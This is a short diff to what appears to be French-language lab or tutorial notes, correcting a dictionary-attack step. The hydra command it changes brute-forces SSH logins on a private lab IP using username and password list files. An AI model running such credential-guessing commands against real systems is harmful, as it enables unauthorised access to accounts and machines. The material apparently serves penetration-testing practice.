@@ -16,4 +16,4 @@
 
 # Step 3 - Attaque par Dictionnaire
 
-`hydra -s 22 -L nomFichierListePassWord.txt -P nomFichierListePassWord.txt 192.168.145.141(IP Cible) -V ssh`
+`hydra -s 22 -L nomFichierListeUsername.txt -P nomFichierListePassWord.txt 192.168.145.141(IP Cible) -V ssh`
